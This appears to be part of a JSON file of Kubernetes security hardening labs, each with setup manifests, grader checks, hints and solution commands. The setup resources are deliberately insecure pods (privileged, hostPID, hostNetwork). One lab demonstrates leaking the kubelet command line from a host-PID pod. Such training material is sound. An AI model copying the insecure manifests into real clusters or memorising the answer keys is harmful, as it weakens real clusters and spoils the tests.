+      "cat <<'EOF' > /root/tools.yaml\napiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: tools\n  namespace: ops\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: tools\n  template:\n    metadata:\n      labels:\n        app: tools\n    spec:\n      containers:\n      - name: app\n        image: busybox:1.36\n        command: [\"sleep\", \"3600\"]\n        securityContext:\n          allowPrivilegeEscalation: false\n      - name: sidecar\n        image: busybox:1.36\n        command: [\"sleep\", \"3600\"]\n        securityContext:\n          allowPrivilegeEscalation: false\nEOF",
+      "kubectl apply -f /root/tools.yaml",
+      "kubectl exec -n ops deploy/tools -c app -- cat /proc/1/status | grep NoNewPrivs",
+      "kubectl exec -n ops deploy/tools -c sidecar -- cat /proc/1/status | grep NoNewPrivs"
+    ],
+    "explanation": "`allowPrivilegeEscalation: false` sets the kernel's `no_new_privs` flag on the container's processes. With it, executing a setuid or setcap binary (`sudo`, `su`, `ping` on older images, or one the attacker planted) no longer grants extra privileges, and file capabilities are ignored. It is one of the cheapest and most effective hardening settings, and the restricted Pod Security Standard requires it.\n\nThe field is per container, so every container, init container and sidecar needs it. It is implied to be `true` when the container is privileged or has `CAP_SYS_ADMIN`, and the API server rejects `allowPrivilegeEscalation: false` together with `privileged: true`.\n\nPrivileged containers disable almost every isolation mechanism: all capabilities, all devices, no AppArmor or seccomp. A log-tailing sidecar never needs that. If it needs host logs, mount them read-only instead.",
+    "references": [
+      "https://kubernetes.io/docs/tasks/configure-pod-container/security-context/",
+      "https://www.kernel.org/doc/html/latest/userspace-api/no_new_privs.html"
+    ]
+  },
+  {
+    "id": "lab-098",
+    "number": 98,
+    "title": "Remove Host Namespaces from a Pod",
+    "domain": 4,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 15,
+    "tags": [
+      "host-namespaces",
+      "pods",
+      "pss"
+    ],
+    "summary": "Show what a pod sharing the host's PID namespace can see, then take the host namespaces away.",
+    "scenario": "Pod `monitor` in namespace `metrics` was created with `hostPID`, `hostIPC` and `hostNetwork`. The vendor says it needs them; you are not convinced.\n\n1. Show the risk: from inside the pod, find the **kubelet's** command line and save it to `/root/leak.txt`.\n2. Recreate the pod (manifest `/root/monitor.yaml`) without any host namespace.\n3. Afterwards `ps` inside the pod must show only the container's own processes.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: metrics\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: monitor\n  namespace: metrics\n  labels:\n    app: monitor\nspec:\n  hostPID: true\n  hostIPC: true\n  hostNetwork: true\n  containers:\n  - name: monitor\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n"
+      ],
+      "files": [
+        {
+          "path": "/root/monitor.yaml",
+          "content": "apiVersion: v1\nkind: Pod\nmetadata:\n  name: monitor\n  namespace: metrics\n  labels:\n    app: monitor\nspec:\n  hostPID: true\n  hostIPC: true\n  hostNetwork: true\n  containers:\n  - name: monitor\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The leak is documented",
+        "checks": [
+          {
+            "type": "fileContains",
+            "path": "/root/leak.txt",
+            "pattern": "kubelet .*--kubeconfig"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "No host namespaces are shared",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "monitor",
+            "query": "spec.hostPID",
+            "namespace": "metrics",
+            "notEquals": true
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "monitor",
+            "query": "spec.hostIPC",
+            "namespace": "metrics",
+            "notEquals": true
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "monitor",
+            "query": "spec.hostNetwork",
+            "namespace": "metrics",
+            "notEquals": true
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "monitor",
+            "query": "status.phase",
+            "namespace": "metrics",
+            "equals": "Running"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "The pod sees only its own processes",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n metrics monitor -- ps",
+            "notContains": "kubelet"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n metrics monitor -- ps",
+            "contains": "sleep 3600"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`kubectl exec -n metrics monitor -- ps` lists every process on the node, with full command lines.",
+        "cost": 5
+      },
+      {
+        "text": "`kubectl exec -n metrics monitor -- ps | grep kubelet > /root/leak.txt` saves the line.",
+        "cost": 5
+      },
+      {
+        "text": "Delete the three `host*` lines from the manifest and run `kubectl replace --force -f /root/monitor.yaml`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "kubectl exec -n metrics monitor -- ps",
+      "kubectl exec -n metrics monitor -- ps | grep kubelet > /root/leak.txt",
+      "sed -i '/^  host\\(PID\\|IPC\\|Network\\): true$/d' /root/monitor.yaml",
+      "cat /root/monitor.yaml",
+      "kubectl replace --force -f /root/monitor.yaml",
+      "kubectl exec -n metrics monitor -- ps"
+    ],
+    "explanation": "Host namespaces remove the isolation between a pod and the node:\n\n- **hostPID** shows every process on the node. Command lines and environment variables (`/proc/<pid>/environ`) leak credentials, and with enough privileges the pod can signal, trace or enter (`nsenter -t 1`) host processes.\n- **hostIPC** shares System V shared memory and semaphores with host processes.\n- **hostNetwork** puts the pod on the node's network stack: it can bind node ports, reach services bound to `localhost` such as the kubelet's or etcd's metrics endpoints, sniff traffic with `NET_RAW`, and bypass NetworkPolicies.\n\nThe baseline Pod Security Standard forbids all three. Genuine node agents (CNI plugins, some monitoring exporters) do need them: run those in a dedicated namespace with a privileged PSA level, owned by the platform team, and keep every other namespace at baseline or restricted.",
+    "references": [
+      "https://kubernetes.io/docs/concepts/security/pod-security-standards/#baseline",
+      "https://kubernetes.io/docs/concepts/security/security-checklist/"
+    ]
+  },
+  {
+    "id": "lab-099",
+    "number": 99,
+    "title": "Set Cluster-Wide Pod Security Defaults",
+    "domain": 4,
+    "difficulty": "expert",
+    "xp": 500,
+    "timeLimitMinutes": 30,
+    "tags": [
+      "pss",
+      "admission",
+      "apiserver",
+      "pod-security-admission"
+    ],
+    "summary": "Configure the PodSecurity admission plugin so that every namespace without labels gets baseline, with exemptions for system namespaces.",
+    "scenario": "Labelling every namespace by hand does not scale: new namespaces start with no protection at all. Configure defaults in the API server instead.\n\n1. Create `/etc/kubernetes/admission/pss.yaml`, an `AdmissionConfiguration` for the `PodSecurity` plugin that by default **enforces baseline** and **audits and warns restricted** (all `latest`).\n2. Exempt the namespaces `kube-system` and `monitoring` (the node exporter there needs host access).\n3. Point the API server at the file with `--admission-control-config-file` and make the directory available inside the API server pod.\n\nTest with `/root/priv-probe.yaml`: it must be rejected in a new namespace but accepted in `monitoring`. The API server must be healthy.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: monitoring\n"
+      ],
+      "files": [
+        {
+          "path": "/root/priv-probe.yaml",
+          "content": "apiVersion: v1\nkind: Pod\nmetadata:\n  name: priv-probe\nspec:\n  hostPID: true\n  containers:\n  - name: probe\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n    securityContext:\n      privileged: true\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The admission configuration has the right defaults and exemptions",
+        "checks": [
+          {
+            "type": "yamlPath",
+            "path": "/etc/kubernetes/admission/pss.yaml",
+            "query": "kind",
+            "equals": "AdmissionConfiguration"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/kubernetes/admission/pss.yaml",
+            "query": "plugins[0].configuration.defaults.enforce",
+            "equals": "baseline"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/kubernetes/admission/pss.yaml",
+            "query": "plugins[0].configuration.defaults.warn",
+            "equals": "restricted"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/kubernetes/admission/pss.yaml",
+            "query": "plugins[0].configuration.defaults.audit",
+            "equals": "restricted"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/kubernetes/admission/pss.yaml",
+            "query": "plugins[0].configuration.exemptions.namespaces",
+            "includes": "monitoring"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The API server loads it and is healthy",
+        "checks": [
+          {
+            "type": "staticPodFlag",
+            "component": "kube-apiserver",
+            "flag": "admission-control-config-file",
+            "value": "/etc/kubernetes/admission/pss.yaml"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/kubernetes/manifests/kube-apiserver.yaml",
+            "query": "spec.volumes[*].hostPath.path",
+            "equals": "/etc/kubernetes/admission"
+          },
+          {
+            "type": "apiServerHealthy"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "Unlabelled namespaces get baseline",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl create ns probe-a >/dev/null; kubectl apply -n probe-a -f /root/priv-probe.yaml",
+            "contains": "violates PodSecurity \"baseline:latest\""
+          }
+        ]
+      },
+      {
+        "id": "o4",
+        "text": "Exempt namespaces are not checked",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl delete pod priv-probe -n monitoring >/dev/null 2>&1; kubectl apply -n monitoring -f /root/priv-probe.yaml",
+            "contains": "pod/priv-probe created"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl run sys-probe -n kube-system --image=busybox:1.36 --overrides='{\"spec\":{\"hostPID\":true}}' -- sleep 3600",
+            "contains": "created"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "The plugin configuration is a `PodSecurityConfiguration` (`pod-security.admission.config.k8s.io/v1`) embedded under `plugins[].configuration` of an `AdmissionConfiguration` (`apiserver.config.k8s.io/v1`).",
+        "cost": 10
+      },
+      {
+        "text": "Exempt namespaces go in `exemptions.namespaces`. Namespace labels still override the defaults for non-exempt namespaces.",
+        "cost": 5
+      },
+      {
+        "text": "The API server runs in a pod: add a `hostPath` volume for `/etc/kubernetes/admission` and a matching `volumeMount`, as for audit policies.",
+        "cost": 15
+      },
+      {
+        "text": "Wait for the API server to come back (`kubectl get nodes`) and check `crictl logs` of the kube-apiserver container if it does not.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "mkdir -p /etc/kubernetes/admission",
+      "cat <<'EOF' > /etc/kubernetes/admission/pss.yaml\napiVersion: apiserver.config.k8s.io/v1\nkind: AdmissionConfiguration\nplugins:\n- name: PodSecurity\n  configuration:\n    apiVersion: pod-security.admission.config.k8s.io/v1\n    kind: PodSecurityConfiguration\n    defaults:\n      enforce: \"baseline\"\n      enforce-version: \"latest\"\n      audit: \"restricted\"\n      audit-version: \"latest\"\n      warn: \"restricted\"\n      warn-version: \"latest\"\n    exemptions:\n      usernames: []\n      runtimeClasses: []\n      namespaces: [\"kube-system\", \"monitoring\"]\nEOF",
+      "cp /etc/kubernetes/manifests/kube-apiserver.yaml /root/kube-apiserver.yaml.bak",
+      "sed -i '/--authorization-mode=/a\\    - --admission-control-config-file=/etc/kubernetes/admission/pss.yaml' /etc/kubernetes/manifests/kube-apiserver.yaml",
+      "sed -i '/^    volumeMounts:/a\\      readOnly: true' /etc/kubernetes/manifests/kube-apiserver.yaml",
+      "sed -i '/^    volumeMounts:/a\\      name: admission' /etc/kubernetes/manifests/kube-apiserver.yaml",
+      "sed -i '/^    volumeMounts:/a\\    - mountPath: /etc/kubernetes/admission' /etc/kubernetes/manifests/kube-apiserver.yaml",
+      "sed -i '/^  volumes:/a\\    name: admission' /etc/kubernetes/manifests/kube-apiserver.yaml",
+      "sed -i '/^  volumes:/a\\      type: DirectoryOrCreate' /etc/kubernetes/manifests/kube-apiserver.yaml",
+      "sed -i '/^  volumes:/a\\      path: /etc/kubernetes/admission' /etc/kubernetes/manifests/kube-apiserver.yaml",
+      "sed -i '/^  volumes:/a\\  - hostPath:' /etc/kubernetes/manifests/kube-apiserver.yaml",
+      "kubectl get nodes",
+      "kubectl create ns probe-a",
+      "kubectl apply -n probe-a -f /root/priv-probe.yaml",
+      "kubectl apply -n monitoring -f /root/priv-probe.yaml"
+    ],
+    "explanation": "The PodSecurity admission plugin reads optional configuration from the API server's `--admission-control-config-file`. Its `defaults` apply to every namespace that has no `pod-security.kubernetes.io/*` label for that mode, so new namespaces are protected from the moment they are created. Labels on a namespace still override the defaults.\n\n`exemptions` skip the checks entirely, by namespace, by RuntimeClass, or by the requesting user. Use them sparingly: an exempt namespace allows privileged pods without even a warning, so whoever can create pods there owns the node. Exempting `kube-system` is common because static and system pods need host access. Prefer labelling such a namespace `privileged` explicitly over exempting it, when you can, because labels are visible and auditable.\n\nLike every file the API server reads, the configuration must be mounted into the static pod. If the file is invalid, the API server does not start and `kubectl` stops working: keep a backup of the manifest and check the container logs with `crictl` while you work.",
+    "references": [
+      "https://kubernetes.io/docs/tasks/configure-pod-container/enforce-standards-admission-controller/",
+      "https://kubernetes.io/docs/concepts/security/pod-security-admission/#exemptions"
+    ]
+  },
+  {
+    "id": "lab-100",
+    "number": 100,
+    "title": "Capstone: Bring a Namespace to Restricted",
+    "domain": 4,
+    "difficulty": "expert",
+    "xp": 500,
+    "timeLimitMinutes": 35,
+    "tags": [
+      "capstone",
+      "pss",
+      "restricted",
+      "securitycontext",
+      "read-only-rootfs"
+    ],
+    "summary": "Fix every workload in a namespace so it passes the restricted standard, then enforce it.",
+    "scenario": "Namespace `checkout` must move to the **restricted** Pod Security Standard. It contains Deployment `web` (nginx, 2 replicas), Deployment `worker` (a privileged busybox) and a stray pod `debug` that uses the host network. The manifests are in `/root/checkout/`.\n\n1. Delete the `debug` pod, it is not needed.\n2. Make `web` and `worker` restricted-compliant **and** give both a read-only root filesystem. `web` may switch to `nginxinc/nginx-unprivileged:1.27`. `worker` must run as uid and gid `10001`.\n3. Enforce `restricted` (version `latest`) on the namespace.\n\nAll replicas of both Deployments must run afterwards.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: checkout\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: web\n  namespace: checkout\nspec:\n  replicas: 2\n  selector:\n    matchLabels:\n      app: web\n  template:\n    metadata:\n      labels:\n        app: web\n    spec:\n      containers:\n      - name: web\n        image: nginx:1.27\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: worker\n  namespace: checkout\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: worker\n  template:\n    metadata:\n      labels:\n        app: worker\n    spec:\n      containers:\n      - name: worker\n        image: busybox:1.36\n        command: [\"sleep\", \"3600\"]\n        securityContext:\n          privileged: true\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: debug\n  namespace: checkout\n  labels:\n    app: debug\nspec:\n  hostNetwork: true\n  containers:\n  - name: debug\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n"
+      ],
+      "files": [
+        {
+          "path": "/root/checkout/web.yaml",
+          "content": "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: web\n  namespace: checkout\nspec:\n  replicas: 2\n  selector:\n    matchLabels:\n      app: web\n  template:\n    metadata:\n      labels:\n        app: web\n    spec:\n      containers:\n      - name: web\n        image: nginx:1.27\n"
+        },
+        {
+          "path": "/root/checkout/worker.yaml",
+          "content": "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: worker\n  namespace: checkout\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: worker\n  template:\n    metadata:\n      labels:\n        app: worker\n    spec:\n      containers:\n      - name: worker\n        image: busybox:1.36\n        command: [\"sleep\", \"3600\"]\n        securityContext:\n          privileged: true\n"
+        },
+        {
+          "path": "/root/checkout/debug.yaml",
+          "content": "apiVersion: v1\nkind: Pod\nmetadata:\n  name: debug\n  namespace: checkout\n  labels:\n    app: debug\nspec:\n  hostNetwork: true\n  containers:\n  - name: debug\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The namespace enforces restricted",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Namespace",
+            "name": "checkout",
+            "query": "metadata.labels['pod-security.kubernetes.io/enforce']",
+            "equals": "restricted"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The debug pod is gone",
+        "checks": [
+          {
+            "type": "resourceExists",
+            "kind": "Pod",
+            "name": "debug",
+            "namespace": "checkout",
+            "negate": true
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "web runs restricted with a read-only root filesystem",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "web",
+            "query": "status.readyReplicas",
+            "namespace": "checkout",
+            "equals": 2
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "web",
+            "query": "spec.template.spec.containers[0].securityContext.readOnlyRootFilesystem",
+            "namespace": "checkout",
+            "equals": true
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl get pods -n checkout -l app=web",
+            "notContains": "CrashLoopBackOff"
+          }
+        ]
+      },
+      {
+        "id": "o4",
+        "text": "worker runs restricted as 10001 with a read-only root filesystem",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "worker",
+            "query": "status.readyReplicas",
+            "namespace": "checkout",
+            "equals": 1
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "worker",
+            "query": "spec.template.spec.containers[0].securityContext.readOnlyRootFilesystem",
+            "namespace": "checkout",
+            "equals": true
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n checkout deploy/worker -- id",
+            "contains": "uid=10001 gid=10001"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n checkout deploy/worker -- cat /proc/1/status | grep CapBnd",
+            "contains": "0000000000000000"
+          }
+        ]
+      },
+      {
+        "id": "o5",
+        "text": "New violating pods are rejected",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl apply -f /root/checkout/debug.yaml",
+            "contains": "violates PodSecurity \"restricted:latest\""
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "Do it in the safe order: fix the workloads, check with `kubectl label --dry-run=server --overwrite ns checkout pod-security.kubernetes.io/enforce=restricted`, then enforce.",
+        "cost": 10
+      },
+      {
+        "text": "Restricted needs `runAsNonRoot`, a seccomp profile, `allowPrivilegeEscalation: false` and `capabilities.drop: [\"ALL\"]`. Privileged is not allowed at all.",
+        "cost": 10
+      },
+      {
+        "text": "The unprivileged nginx image writes to `/tmp`. Mount an `emptyDir` there when the root filesystem is read-only.",
+        "cost": 15
+      },
+      {
+        "text": "busybox runs as root by default, so `runAsNonRoot` needs an explicit `runAsUser`.",
+        "cost": 10
+      }
+    ],
+    "solution": [
+      "kubectl delete pod debug -n checkout",
+      "cat <<'EOF' > /root/checkout/web.yaml\napiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: web\n  namespace: checkout\nspec:\n  replicas: 2\n  selector:\n    matchLabels:\n      app: web\n  template:\n    metadata:\n      labels:\n        app: web\n    spec:\n      securityContext:\n        runAsNonRoot: true\n        seccompProfile:\n          type: RuntimeDefault\n      containers:\n      - name: web\n        image: nginxinc/nginx-unprivileged:1.27\n        securityContext:\n          allowPrivilegeEscalation: false\n          readOnlyRootFilesystem: true\n          capabilities:\n            drop: [\"ALL\"]\n        volumeMounts:\n        - name: tmp\n          mountPath: /tmp\n      volumes:\n      - name: tmp\n        emptyDir: {}\nEOF",
+      "cat <<'EOF' > /root/checkout/worker.yaml\napiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: worker\n  namespace: checkout\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: worker\n  template:\n    metadata:\n      labels:\n        app: worker\n    spec:\n      securityContext:\n        runAsNonRoot: true\n        runAsUser: 10001\n        runAsGroup: 10001\n        seccompProfile:\n          type: RuntimeDefault\n      containers:\n      - name: worker\n        image: busybox:1.36\n        command: [\"sleep\", \"3600\"]\n        securityContext:\n          allowPrivilegeEscalation: false\n          readOnlyRootFilesystem: true\n          capabilities:\n            drop: [\"ALL\"]\nEOF",
+      "kubectl apply -f /root/checkout/web.yaml -f /root/checkout/worker.yaml",
+      "kubectl get pods -n checkout",
+      "kubectl label --dry-run=server --overwrite ns checkout pod-security.kubernetes.io/enforce=restricted",
+      "kubectl label ns checkout pod-security.kubernetes.io/enforce=restricted pod-security.kubernetes.io/enforce-version=latest",
+      "kubectl apply -f /root/checkout/debug.yaml"
+    ],
+    "explanation": "Moving a namespace to restricted is a sequence, not a single label:\n\n1. **Inventory** with a server-side dry run of the label: it lists every pod that would be rejected and why.\n2. **Fix** each workload's pod template: `runAsNonRoot` (and a `runAsUser` when the image runs as root), `seccompProfile: RuntimeDefault`, `allowPrivilegeEscalation: false`, `capabilities.drop: [\"ALL\"]`, no privileged containers, no host namespaces or hostPath volumes.\n3. **Verify** the pods start: admission is only the first gate, the kubelet still checks `runAsNonRoot`, and a read-only root filesystem needs writable volumes for the paths the application writes to.\n4. **Enforce** the label (and keep `warn`/`audit` at the same level so that developers see issues before they deploy).\n\nA read-only root filesystem is not required by restricted, but it complements it: together they leave an attacker who gets code execution as an unprivileged user, with no capabilities, no way to escalate, and nowhere persistent to write.",
+    "references": [
+      "https://kubernetes.io/docs/concepts/security/pod-security-standards/#restricted",
+      "https://kubernetes.io/docs/tutorials/security/ns-level-pss/"
+    ]
+  }
+]
